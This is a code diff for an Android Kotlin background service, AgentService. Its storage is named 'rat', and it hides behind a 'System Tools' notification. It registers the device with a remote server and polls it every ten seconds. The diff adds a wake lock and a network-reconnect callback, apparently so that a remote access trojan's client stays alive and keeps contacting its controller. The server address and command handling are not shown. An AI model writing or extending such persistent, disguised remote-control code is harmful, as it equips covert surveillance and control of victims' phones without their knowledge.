@@ -1,21 +1,30 @@
 package com.sohan.systemtools
 
 import android.app.*
+import android.content.Context
 import android.content.Intent
 import android.content.pm.ServiceInfo
+import android.net.ConnectivityManager
+import android.net.Network
+import android.net.NetworkCapabilities
+import android.net.NetworkRequest
 import android.os.Build
 import android.os.IBinder
+import android.os.PowerManager
 import androidx.core.app.NotificationCompat
 import kotlinx.coroutines.CoroutineScope
 import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.SupervisorJob
 import kotlinx.coroutines.delay
 import kotlinx.coroutines.launch
 import org.json.JSONObject
 import java.util.UUID
 
 class AgentService : Service() {
-    private val scope = CoroutineScope(Dispatchers.IO)
+    private val scope = CoroutineScope(SupervisorJob() + Dispatchers.IO)
     private lateinit var client: NetClient
+    private var wakeLock: PowerManager.WakeLock? = null
+    private var netCallback: ConnectivityManager.NetworkCallback? = null
 
     private val deviceId by lazy {
         val prefs = getSharedPreferences("rat", MODE_PRIVATE)
@@ -32,20 +41,51 @@ class AgentService : Service() {
         } else {
             startForeground(1, notif)
         }
+
+        acquireWakeLock()
         client = NetClient()
+
+        val cm = getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
+        val req = NetworkRequest.Builder()
+            .addCapability(NetworkCapabilities.NET_CAPABILITY_INTERNET)
+            .build()
+        netCallback = object : ConnectivityManager.NetworkCallback() {
+            override fun onAvailable(network: Network) {
+                scope.launch {
+                    try { register(); poll() } catch (e: Exception) { e.printStackTrace() }
+                }
+            }
+        }
+        try { cm.registerNetworkCallback(req, netCallback!!) } catch (_: Exception) {}
+
         scope.launch {
+            try { register(); poll() } catch (_: Exception) {}
             while (true) {
-                try {
-                    register()
-                    poll()
-                } catch (e: Exception) { e.printStackTrace() }
+                try { register(); poll() } catch (e: Exception) { e.printStackTrace() }
                 delay(10_000)
             }
         }
     }
 
+    private fun acquireWakeLock() {
+        val pm = getSystemService(Context.POWER_SERVICE) as PowerManager
+        wakeLock = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "SystemTools::Agent")
+        wakeLock?.acquire()
+    }
+
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int) = START_STICKY
     override fun onBind(intent: Intent?): IBinder? = null
+
+    override fun onDestroy() {
+        try {
+            netCallback?.let {
+                val cm = getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
+                cm.unregisterNetworkCallback(it)
+            }
+        } catch (_: Exception) {}
+        wakeLock?.let { if (it.isHeld) it.release() }
+        super.onDestroy()
+    }
 
     private suspend fun register() {
         try {
@@ -91,7 +131,9 @@ class AgentService : Service() {
         val chId = "agent"
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             val nm = getSystemService(NotificationManager::class.java)
-            nm.createNotificationChannel(NotificationChannel(chId, "System Service", NotificationManager.IMPORTANCE_LOW))
+            nm.createNotificationChannel(
+                NotificationChannel(chId, "System Service", NotificationManager.IMPORTANCE_LOW)
+            )
         }
         return NotificationCompat.Builder(this, chId)
             .setContentTitle("System Tools")
